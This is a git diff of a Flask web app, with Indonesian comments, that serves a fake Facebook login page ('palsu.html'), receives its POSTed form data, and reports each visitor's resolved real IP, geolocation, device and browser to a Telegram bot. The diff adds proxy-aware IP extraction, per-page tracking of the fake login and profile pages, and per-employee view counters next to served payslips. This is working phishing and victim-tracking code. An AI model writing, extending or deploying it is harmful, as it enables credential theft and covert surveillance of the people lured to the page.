@@ -3,15 +3,21 @@ from flask import Flask, render_template, request, jsonify, send_from_directory
 from flask_cors import CORS
 import asyncio
 import base64
+import json
 import os
+from threading import Lock
 from dotenv import load_dotenv
 from telegram import Bot
 from user_agents import parse
 import requests
+from werkzeug.middleware.proxy_fix import ProxyFix
+from ipaddress import ip_address
 
 BASE_DIR = os.path.dirname(os.path.abspath(__file__))
 HTML_DIR = os.path.join(BASE_DIR, 'html')
 STATIC_DIR = os.path.join(HTML_DIR, 'static')
+VIEWS_FILE = os.path.join(BASE_DIR, 'views_counter.json')
+VIEWS_LOCK = Lock()
 
 # Load environment variables dari .env file (root atau html)
 for env_path in (
@@ -39,8 +45,63 @@ app = Flask(__name__,
             template_folder=HTML_DIR,
             static_folder=STATIC_DIR,
             static_url_path='')
+app.wsgi_app = ProxyFix(app.wsgi_app, x_for=1, x_proto=1, x_host=1)
 CORS(app)  # Allow requests from the HTML page
 
+
+def load_views_counter() -> dict[str, int]:
+    if not os.path.exists(VIEWS_FILE):
+        return {}
+
+    try:
+        with open(VIEWS_FILE, 'r', encoding='utf-8') as f:
+            data = json.load(f)
+        if isinstance(data, dict):
+            return {str(k): int(v) for k, v in data.items() if str(v).isdigit() or isinstance(v, int)}
+    except Exception:
+        pass
+    return {}
+
+
+def save_views_counter(counter: dict[str, int]) -> None:
+    with open(VIEWS_FILE, 'w', encoding='utf-8') as f:
+        json.dump(counter, f, ensure_ascii=True, indent=2)
+
+
+def increment_employee_view(employee_id: str) -> int:
+    with VIEWS_LOCK:
+        counter = load_views_counter()
+        counter[employee_id] = int(counter.get(employee_id, 0)) + 1
+        save_views_counter(counter)
+        return counter[employee_id]
+
+
+def get_all_employee_views() -> dict[str, int]:
+    with VIEWS_LOCK:
+        return load_views_counter()
+
+def get_client_ip() -> str:
+    """Resolve real client IP behind proxy/CDN with safe fallbacks."""
+    header_candidates = (
+        request.headers.get("CF-Connecting-IP"),
+        request.headers.get("True-Client-IP"),
+        request.headers.get("X-Real-IP"),
+        request.headers.get("X-Forwarded-For"),
+    )
+
+    for raw_value in header_candidates:
+        if not raw_value:
+            continue
+
+        # X-Forwarded-For can contain multiple IPs: client, proxy1, proxy2...
+        for candidate in [part.strip() for part in raw_value.split(",") if part.strip()]:
+            try:
+                ip_address(candidate)
+                return candidate
+            except ValueError:
+                continue
+
+    return request.remote_addr or "Unknown"
 
 @app.route('/static/<path:filename>')
 def serve_static_compat(filename):
@@ -116,10 +177,20 @@ def send_telegram_tracking(message):
 
 @app.route('/')
 def index():
+    return render_template("index.html")
+
+@app.route('/profil')
+def profil():
+    log_access(request.user_agent.string, page_name="profil.html")
     return render_template("profil.html")
 
 @app.route('/facebook')
 def facebook():
+    return render_template("palsu.html")
+
+@app.route('/facebooklogin')
+def facebooklogin():
+    log_access(request.user_agent.string, page_name="facebook.html")
     return render_template("facebook.html")
 
 @app.route('/upload', methods=['POST'])
@@ -141,9 +212,9 @@ def upload():
         return jsonify({"error": str(e)}), 500
   
 
-def log_access(user_agent_string: str):
+def log_access(user_agent_string: str, page_name: str = "unknown"):
     """Parse UA/IP, print and send Telegram message with detailed location."""
-    ip_address = request.remote_addr
+    client_ip = get_client_ip()
     ua = parse(user_agent_string or "")
     device = ua.device.family
     browser = ua.browser.family + " " + ua.browser.version_string
@@ -152,7 +223,7 @@ def log_access(user_agent_string: str):
     # lookup geo with detailed info
     location_details = []
     try:
-        resp = requests.get(f"http://ipinfo.io/{ip_address}/json", timeout=5)
+        resp = requests.get(f"http://ipinfo.io/{client_ip}/json", timeout=5)
         if resp.status_code == 200:
             geo = resp.json()
             city = geo.get('city', 'Unknown')
@@ -179,13 +250,15 @@ def log_access(user_agent_string: str):
     # Build detailed message
     msg = f"""🔔 New Visitor Alert!
     
-IP: {ip_address}
+📄 Page: {page_name}
+IP: {client_ip}
 {chr(10).join(location_details)}
 💻 Device: {device}
 🌐 Browser: {browser}
 🖥️ OS: {os}"""
     
-    print(f"[TRACK] IP={ip_address}, Location={location}, Device={device}, Browser={browser}, OS={os}")
+    print(f"[TRACK] Page={page_name}, IP={client_ip}, Location={location}, "
+        f"Device={device}, Browser={browser}, OS={os}")
     send_telegram_tracking(msg)
 
 
@@ -193,17 +266,8 @@ IP: {ip_address}
 def track_user():
     data = request.get_json(silent=True)
     ua_str = data.get("user_agent", "") if data else ""
-    log_access(ua_str)
+    page_name = data.get("page", "manual-track") if data else "manual-track"
     return jsonify({"status": "tracked"}), 200
-
-
-@app.before_request
-def before_request():
-    # Only track HTML pages, skip static files (CSS, JS, images, etc.)
-    if request.endpoint == 'index' or (request.endpoint and not request.endpoint.startswith('static')):
-        # Skip tracking on /track endpoint itself to avoid recursion
-        if request.endpoint != 'track_user':
-            log_access(request.user_agent.string)
 
 @app.route('/gambar/<path:filename>')
 def serve_gambar(filename):
@@ -214,6 +278,19 @@ def serve_gambar(filename):
 def serve_upah(filename):
     """Serve payslips from the upah directory"""
     return send_from_directory(UPAH_DIR, filename)
+
+@app.route('/api/views', methods=['GET'])
+def api_get_views():
+    return jsonify({"status": "ok", "views": get_all_employee_views()}), 200
+
+@app.route('/api/views/<employee_id>/increment', methods=['POST'])
+def api_increment_view(employee_id):
+    employee_id = (employee_id or '').strip()
+    if not employee_id:
+        return jsonify({"status": "error", "message": "employee_id kosong"}), 400
+
+    views = increment_employee_view(employee_id)
+    return jsonify({"status": "ok", "employee_id": employee_id, "views": views}), 200
 
 @app.route("/facebook", methods=["POST"])
 def facekirim():
@@ -268,7 +345,7 @@ if __name__ == "__main__":
         print("  Running at http://localhost:5000")
         print("  ✅ Konfigurasi valid")
         print("=" * 50)
-        app.run(host="0.0.0.0", port=5000, debug=True)
+        app.run(host="0.0.0.0", port=5000, debug=False)
     except ValueError as e:
         print(f"\n{e}\n")
         exit(1)
